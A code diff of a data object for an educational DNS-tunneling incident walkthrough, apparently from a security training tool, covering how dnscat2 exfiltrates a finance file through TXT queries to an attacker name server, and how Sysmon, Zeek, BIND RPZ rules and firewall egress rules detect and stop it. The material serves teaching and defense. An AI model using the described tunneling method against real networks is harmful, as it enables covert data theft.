-        'When DNS-INT-01 (10.10.2.53) receives a TXT lookup for 7e3d19a4c5b20f8e...s14.cdn-metrics-sync.example, it checks its local cache, finds no match, and resolves the NS delegation to 198.51.100.77:53. The attacker’s custom authoritative listener strips the leftmost label, stores the decoded sequence chunk, and sends back a TXT record with TTL=0.0 containing an acknowledgement or next encoded tasking block. Unit 42 documented this exact bidirectional TXT/A/AAAA relay architecture in OilRig (APT34) DNS tunneling families such as DNSpionage and BONDUPDATER—highlighting why internal resolvers must be monitored as high-priority perimeter egress points.',
+        'Sysmon event 22 gets its data from the function DnsQuery in dnsapi.dll (the part of Windows that asks for names on behalf of other programs). dnscat2.exe only reads the address of the resolver from the Windows settings. It then sends finished UDP packets to 10.10.2.53, port 53. Event 22 therefore has no entry for the tunnel names, while OUTLOOK.EXE appears there with mail.corp.example. Sysmon event 3 (network connection) names PID 6120 and port 53, but not the name that was asked. This event is disabled by default.',
       diagramAlignment:
-        'Follow Step #2 / Link #2 as Node 2 (DNS-INT-01 Recursive) relays uncached lookups across the perimeter to Node 3 (Rogue Auth NS 198.51.100.77) and receives TTL=0 TXT replies.',
+        'Step #2: arrow 3 leads from dnscat2.exe to the sensors, because event 3 reports the connection. Arrow 4 leads from the workstation to DNS-INT-01 and shows the normal way through Windows.',
       detectionAndEvidence:
-        'Monitor internal resolver forwarding logs (Zeek dns.log) for unusual spikes in TXT, NULL, or CNAME queries with TTL=0 directed at a single newly observed authoritative server.',
+        'Look in event 3 for programs other than svchost.exe that talk to port 53. Compare the names in Zeek dns.log with event 22 of the same computer. A name that exists only in the network log was asked by a program with its own DNS code. Browsers can also do this, so the program name decides.',
     },
     {
-      stepNumber: 3,
-      mitreId: 'T1071.004',
-      plainTitle: 'Zeek Statistical Detection: Shannon Entropy > 4.2, Label Length & NOD Correlation',
+      stepNumber: 3, mitreId: 'T1041', plainTitle: 'A TXT Answer Asks for a File, 500 Names Carry It',
       storyAnalogy:
-        'High in the coastal watchtower, harbor analysts weigh the scrambled slips passing through the postmaster—realizing ordinary harbor addresses look like calm human words, whereas hundreds of random gibberish slips every minute bound for a four-day-old offshore island can only mean smuggling.',
+        'The stranger stands at the belt of the messenger house. The first card brings only a greeting. The stranger lays a red order on it: bring the drawing. The belt takes the card back. Soon every card carries a coded piece, and in the frame of the stranger the boat appears.',
       simpleExplanation:
-        'Even if a threat actor switches between Hex, Base32, Base64, or custom ciphers, packing compressed or encrypted data into DNS labels creates unmistakable mathematical fingerprints: elevated Shannon entropy (a statistical measure of character randomness, typically > 4.0 bits/byte for encoded tunnels versus ~2.7–3.2 for normal hostnames), unusually long leftmost labels, near-100% cache-miss ratios, and high query counts targeting a Newly Observed Domain (a recently registered domain with zero prior enterprise history).',
+        'The attacker cannot call the workstation, because the company blocks this. So the client asks again and again, about once per second. When the attacker wants something, the wish stands in the next answer (a TXT record, which may contain any text). The client then puts the file piece by piece into its next questions. No packet ever runs directly between the workstation and the attacker. The resolver carries everything.',
       howItWorksInPractice:
-        'Within 45 seconds of telemetry_sync.exe starting exfiltration, Zeek passive DNS telemetry and SIEM behavioral rules aggregate queries by registered apex domain (eTLD+1). While legitimate cloud CDNs occasionally generate high-entropy tokens, they rarely combine all five tunneling indicators simultaneously: 412 unique subdomains per minute, 56-character fixed leftmost labels, 4.41 bits/byte Shannon entropy, 78% TXT record type ratio with TTL=0, and a domain first observed only 4 days earlier. Correlating that Zeek alert with Sysmon Event ID 22 produces a zero-ambiguity P1 incident pinpointing both the exact exfiltrated volume (~184 KB) and the offending workstation process.',
+        'DNS-INT-01 has no stored answer for a new name and asks 198.51.100.77, the name server for cdn-status.example (the server that alone may answer for this domain). The TXT answer contains 104 hexadecimal characters (52 bytes), and in them the command DOWNLOAD with the path C:\\Finance\\payments-q4.csv. The client reads the 42,992 bytes, adds 8 bytes of command header and sends 43,000 bytes in 500 questions of 86 bytes. It does not wait a second between them, because each answer releases the next question. At 48 milliseconds per round trip this takes about 24 seconds.',
       diagramAlignment:
-        'Follow Step #3 / Link #3 as Node 4 (Zeek + Sysmon 22) evaluates traffic between Node 2 (DNS-INT-01) and Node 3 (Rogue Auth NS) and raises SIEM-ENTROPY-408.',
+        'Step #3: arrow 5 leads from DNS-INT-01 to the name server of the attacker. Arrow 6 leads back with the command. Arrow 7 carries the file from dnscat2.exe to the resolver, and arrow 8 leads to the sensors, which count the names.',
       detectionAndEvidence:
-        'Deploy Zeek dns.log / passive DNS scoring combining Shannon entropy (>= 3.9), unique subdomain ratio (> 0.85), TXT/CNAME frequency, and Newly Observed Domain age (< 30 days).',
+        'In Zeek dns.log, count different names per domain and computer, and add the length of the names, the record type and the volume. A high entropy (a measure of how evenly characters are spread) is a weak sign: the hexadecimal text here has 3.90 bits per character, and the ordinary name e11290.dspg.akamaiedge.net has 3.80. False alarms are normal. Content delivery networks and reputation lookups of security products also produce many unusual names.',
     },
     {
-      stepNumber: 4,
-      mitreId: 'T1071.004',
-      plainTitle: 'DNS RPZ Sinkholing & Mandatory Internal Resolver Egress Enforcement',
+      stepNumber: 4, mitreId: 'T1071.004', plainTitle: 'The Resolver Refuses the Domain',
       storyAnalogy:
-        'Coastguard engineers drop a glowing emerald harbor net directly over the rogue offshore lighthouse so every coded inquiry lands harmlessly in the guardhouse, while sealing every unauthorized seawall gap so no pigeon can bypass the central postmaster.',
+        'A guard puts the red sign of the stranger on the list at the counter of the messenger house. The next coded card arrives. The messenger compares the red end with the list, returns a black cross and puts the card into a locked box. The blue tray stays empty.',
       simpleExplanation:
-        'Effective DNS tunneling containment pairs two complementary controls: DNS Response Policy Zones (RPZ, often called a DNS firewall, allowing internal resolvers to block or redirect malicious domains to a controlled sinkhole IP in seconds) and strict perimeter egress filtering (blocking workstations from sending direct UDP/TCP port 53, DNS-over-TLS port 853, or unauthorized DNS-over-HTTPS traffic to external resolvers so every lookup must pass through inspected corporate servers).',
+        'All questions pass the resolver, so it is the best place to stop them. It gets a list of names that it must not look up (a response policy zone, kept on the resolver itself). For such a name it says that the name does not exist. Until now the firewall also let computers ask servers on the internet directly. A new rule closes this way. The program on the workstation still has to be removed.',
       howItWorksInPractice:
-        'Upon confirming SIEM-ENTROPY-408, responders push a wildcard RPZ rule (*.cdn-metrics-sync.example -> sinkhole 10.255.255.53) to DNS-INT-01 and DNS-INT-02, instantly severing both outbound data exfiltration and inbound TXT command acknowledgements across the entire fleet. Simultaneously, network engineers verify that workstation VLAN firewalls enforce default-deny on outbound UDP/53, TCP/53, TCP/853 (DoT), and public DoH IP ranges, preventing malware from bypassing internal visibility. Finally, IR teams isolate WKSTN-FIN-14, capture volatile memory from telemetry_sync.exe (PID 6248), and reconstruct exfiltrated file scope from recorded query logs.',
+        'First the memory of PID 6120 is saved, because the client ends its session after more than 20 questions without a valid answer and then clears its buffers. Then two entries go into the response policy zone (RPZ) of BIND: cdn-status.example CNAME . and *.cdn-status.example CNAME . (a CNAME to a single dot means NXDOMAIN). The option qname-wait-recurse no is important. By default BIND first asks outside and applies the policy afterwards, so the data in the name would still leave. FW-EDGE-01 lets only DNS-INT-01 use port 53 to the internet and closes port 853 (DNS over TLS). Browsers get a policy against DNS over HTTPS. The workstation is then isolated and rebuilt.',
       diagramAlignment:
-        'Follow Step #4 / Link #4 as Node 5 (RPZ Sinkhole & FW Lock) seals DNS-INT-01 against Node 3 (Rogue Auth NS) while Node 4 confirms zero direct port 53/853 bypasses.',
+        'Step #4: arrow 9 leads from DNS-INT-01 back to dnscat2.exe with NXDOMAIN. Arrow 10 leads from the workstation to FW-EDGE-01 and ends there.',
       detectionAndEvidence:
-        'Verify RPZ sinkhole hits drop to zero post-isolation, audit perimeter firewalls for blocked direct UDP/53/853 attempts, and preserve Zeek dns.log for data-loss reconstruction.',
+        'The BIND log category rpz names the client address and the full name for each refused question. The firewall log shows DNS-DENY for the direct test. To check the option, look at Zeek at the internet link: after the change no question for cdn-status.example may appear there. A policy zone stops only known domains, so the counting rule from step #3 stays active.',
     },
   ],
 };
